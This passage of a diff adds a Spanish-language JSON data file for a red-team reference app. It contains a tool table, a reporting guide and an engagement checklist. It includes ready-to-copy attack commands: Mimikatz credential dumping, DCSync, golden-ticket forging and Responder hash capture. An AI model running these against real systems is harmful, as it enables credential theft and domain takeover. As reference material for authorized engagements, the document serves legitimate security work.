+   "desc": "Los comandos que más se repiten en un engagement, todos en un lugar. Usá {{TARGET}}/{{DOMAIN}}/{{DC}}/{{USER}}/{{PASS}}/{{HASH}} — configurá tus valores en ⚙ Variables y se completan solos al copiar.",
+   "content": [
+    {
+     "type": "table",
+     "h": [
+      "Herramienta",
+      "Qué es",
+      "Uso típico"
+     ],
+     "r": [
+      [
+       "netexec (antes CrowdMapExec/CME)",
+       "Navaja suiza de enumeración y ejecución remota",
+       "netexec smb {{TARGET}} -u {{USER}} -p '{{PASS}}'"
+      ],
+      [
+       "Impacket",
+       "Suite de Python para protocolos de Windows (SMB, Kerberos, RPC)",
+       "secretsdump.py, psexec.py, GetUserSPNs.py, wmiexec.py"
+      ],
+      [
+       "BloodHound / SharpHound",
+       "Mapeo de caminos de ataque en Active Directory",
+       "Ver sección Enumeración de AD"
+      ],
+      [
+       "Mimikatz",
+       "Extracción de credenciales en memoria (LSASS), tickets Kerberos",
+       "sekurlsa::logonpasswords, lsadump::dcsync, kerberos::golden"
+      ],
+      [
+       "Responder",
+       "Poisoning LLMNR/NBT-NS/mDNS para capturar hashes NTLMv2",
+       "responder -I eth0 -wrf"
+      ],
+      [
+       "evil-winrm",
+       "Shell interactiva de PowerShell sobre WinRM",
+       "evil-winrm -i {{TARGET}} -u {{USER}} -p '{{PASS}}'"
+      ],
+      [
+       "Chisel / Ligolo-ng",
+       "Túneles y pivoteo de red hacia segmentos internos",
+       "Ver sección Movimiento lateral"
+      ],
+      [
+       "nuclei",
+       "Escaneo de vulnerabilidades conocidas con templates",
+       "nuclei -u https://{{TARGET}} -severity critical,high"
+      ],
+      [
+       "hashcat",
+       "Crackeo de hashes offline con GPU",
+       "hashcat -m 1000 hashes.txt rockyou.txt"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Mimikatz — comandos esenciales"
+    },
+    {
+     "type": "code",
+     "lang": "shell",
+     "lines": [
+      "privilege::debug",
+      "sekurlsa::logonpasswords        # credenciales de sesiones activas en memoria",
+      "lsadump::sam                    # hashes locales desde el registro SAM",
+      "lsadump::dcsync /domain:{{DOMAIN}} /user:krbtgt   # requiere privilegios de replicación",
+      "kerberos::golden /user:{{USER}} /domain:{{DOMAIN}} /sid:<SID> /krbtgt:<HASH> /ptt"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "reporting",
+   "icon": "📝",
+   "title": "Reporting y Hallazgos",
+   "badge": "Lo que realmente se entrega",
+   "desc": "El valor de un red team está en el reporte, no en haber \"ganado\". Un hallazgo sin evidencia clara y sin remediación accionable no sirve.",
+   "content": [
+    {
+     "type": "sub",
+     "title": "Estructura de un hallazgo"
+    },
+    {
+     "type": "grid",
+     "items": [
+      {
+       "i": "📌",
+       "t": "Título claro",
+       "d": "Describe el problema en una línea, sin jerga innecesaria (\"Kerberoasting permite comprometer cuenta de servicio con privilegios de Domain Admin\")",
+       "c": "b"
+      },
+      {
+       "i": "📊",
+       "t": "Severidad",
+       "d": "Con una rúbrica consistente (ver tabla abajo), no \"a ojo\"",
+       "c": "y"
+      },
+      {
+       "i": "🔬",
+       "t": "Evidencia reproducible",
+       "d": "Comandos exactos, capturas de pantalla, timestamps. Otro analista debería poder reproducirlo con esos datos",
+       "c": "g"
+      },
+      {
+       "i": "💥",
+       "t": "Impacto de negocio",
+       "d": "Traducir la técnica a consecuencia real: \"esto permite leer el correo de cualquier ejecutivo\", no solo \"T1558.003\"",
+       "c": "r"
+      },
+      {
+       "i": "🛠️",
+       "t": "Remediación accionable",
+       "d": "Pasos concretos, priorizados. \"Mejorar la seguridad\" no es una remediación",
+       "c": "g"
+      }
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Rúbrica de severidad"
+    },
+    {
+     "type": "table",
+     "h": [
+      "Severidad",
+      "Criterio"
+     ],
+     "r": [
+      [
+       "Crítica",
+       "Compromiso de dominio completo (Domain Admin) o acceso a datos regulados/masivos, sin interacción del usuario"
+      ],
+      [
+       "Alta",
+       "Escalada de privilegios significativa o movimiento lateral amplio, requiere alguna condición pero es altamente explotable"
+      ],
+      [
+       "Media",
+       "Requiere condiciones específicas (ventana de tiempo, configuración particular) o impacto acotado a un sistema"
+      ],
+      [
+       "Baja",
+       "Información útil para un atacante pero sin camino directo a impacto (ej: banner grabbing revela versión desactualizada sin exploit público)"
+      ],
+      [
+       "Informativa",
+       "Buenas prácticas, hardening recomendado, sin vulnerabilidad explotada"
+      ]
+     ]
+    },
+    {
+     "type": "sub",
+     "title": "Plantilla de reporte (estructura mínima)"
+    },
+    {
+     "type": "code",
+     "lang": "markdown",
+     "lines": [
+      "# Reporte de Red Team — {{DOMAIN}}",
+      "",
+      "## 1. Resumen ejecutivo",
+      "   Objetivo del engagement, resultado general, riesgo de negocio en lenguaje no técnico",
+      "",
+      "## 2. Alcance y metodología",
+      "   RoE, ventana de tiempo, fases ejecutadas (mapeadas a MITRE ATT&CK)",
+      "",
+      "## 3. Narrativa del ataque (kill chain)",
+      "   Paso a paso cronológico: cómo se llegó del punto A (acceso inicial) al objetivo final",
+      "",
+      "## 4. Hallazgos detallados",
+      "   Uno por uno: título, severidad, CVSS/rúbrica propia, evidencia, impacto, remediación",
+      "",
+      "## 5. Detección y respuesta observadas",
+      "   Qué detectó el blue team, en qué momento, tiempo de respuesta (si aplica — purple team)",
+      "",
+      "## 6. Recomendaciones priorizadas",
+      "   Lista corta de lo más importante a corregir primero",
+      "",
+      "## 7. Anexos",
+      "   Logs completos, scripts usados, lista de IOCs generados durante el test"
+     ]
+    }
+   ]
+  },
+  {
+   "id": "checklist",
+   "icon": "✅",
+   "title": "Checklist de Engagement",
+   "badge": "Antes / durante / después",
+   "desc": "Se guarda en tu navegador. Sirve como lista de control a lo largo de todo el engagement, no solo al principio.",
+   "content": [
+    {
+     "type": "checklist",
+     "id": "during",
+     "title": "Durante el engagement",
+     "items": [
+      {
+       "id": "log",
+       "label": "Registrar cada comando ejecutado con timestamp (terminal logging / script)"
+      },
+      {
+       "id": "screenshots",
+       "label": "Capturar evidencia en el momento (no reconstruir después de memoria)"
+      },
+      {
+       "id": "scope-check",
+       "label": "Verificar que cada objetivo nuevo siga dentro del alcance antes de atacarlo"
+      },
+      {
+       "id": "comms",
+       "label": "Mantener canal de comunicación con el contacto del cliente según lo acordado"
+      },
+      {
+       "id": "stop",
+       "label": "Si aparece algo fuera de script (otro atacante, dato sensible no esperado) — parar y avisar"
+      },
+      {
+       "id": "persist-log",
+       "label": "Loguear cada mecanismo de persistencia instalado, con host y método exacto"
+      }
+     ]
+    },
+    {
+     "type": "checklist",
+     "id": "post",
+     "title": "Cierre del engagement",
+     "items": [
+      {
+       "id": "cleanup",
+       "label": "Revertir TODA la persistencia instalada (tareas, servicios, cuentas, claves de registro)"
+      },
+      {
+       "id": "creds-rotate",
+       "label": "Avisar al cliente qué credenciales quedaron comprometidas para que las rotación"
+      },
+      {
+       "id": "evidence-secure",
+       "label": "Asegurar evidencia sensible (cifrado, canal seguro, expiración de acceso)"
+      },
+      {
+       "id": "report-draft",
+       "label": "Reporte en borrador entregado para revisión técnica antes de la versión final"
+      },
+      {
+       "id": "debrief",
+       "label": "Sesión de debrief con el cliente (y con el blue team, si es purple team)"
+      },
+      {
+       "id": "data-destroy",
+       "label": "Destruir copias de datos sensibles del cliente que no sean necesarias como evidencia"
+      }
+     ]
+    }
+   ]
+  }
+ ],
+ "navGroups": [
+  {
+   "t": "Pre-engagement",
+   "items": [
+    {
+     "id": "rules",
+     "i": "📜",
+     "l": "Reglas (RoE)"
+    },
+    {
+     "id": "checklist",
+     "i": "✅",
+     "l": "Checklist"
+    }
+   ]
+  },
+  {
+   "t": "Metodología",
+   "items": [
+    {
+     "id": "fases",
+     "i": "🧭",
+     "l": "Fases"
+    }
+   ]
+  },
+  {
+   "t": "Reconocimiento",
+   "items": [
+    {
+     "id": "osint",
+     "i": "🔎",
+     "l": "OSINT"
+    },
+    {
+     "id": "scanning",
+     "i": "📡",
+     "l": "Escaneo"
+    }
+   ]
+  },
+  {
+   "t": "Explotación",
+   "items": [
+    {
+     "id": "initial-access",
+     "i": "🪝",
+     "l": "Acceso inicial"
+    }
+   ]
+  },
+  {
+   "t": "Active Directory",
+   "items": [
+    {
+     "id": "ad-enum",
+     "i": "🗂️",
+     "l": "Enumeración"
+    },
+    {
+     "id": "ad-attacks-rt",
+     "i": "🏛️",
+     "l": "Ataques AD"
+    }
+   ]
+  },
+  {
+   "t": "Post-explotación",
+   "items": [
+    {
+     "id": "lateral",
+     "i": "➡️",
+     "l": "Mov. lateral"
+    },
+    {
+     "id": "privesc",
+     "i": "⬆️",
+     "l": "Escalada"
+    },
+    {
+     "id": "persistence",
+     "i": "🔗",
+     "l": "Persistencia"
+    }
+   ]
+  },
+  {
+   "t": "Cloud",
+   "items": [
+    {
+     "id": "cloud-entra",
+     "i": "☁️",
+     "l": "Cloud / Entra ID"
+    }
+   ]
+  },
+  {
+   "t": "Exfil & C2",
+   "items": [
+    {
+     "id": "exfil-c2",
+     "i": "📤",
+     "l": "Exfil y C2"
+    }
+   ]
+  },
+  {
+   "t": "Referencia",
+   "items": [
+    {
+     "id": "toolbox-rt",
+     "i": "🧰",
+     "l": "Toolbox"
+    },
+    {
+     "id": "reporting",
+     "i": "📝",
+     "l": "Reporting"
+    }
+   ]
+  }
+ ]
+}
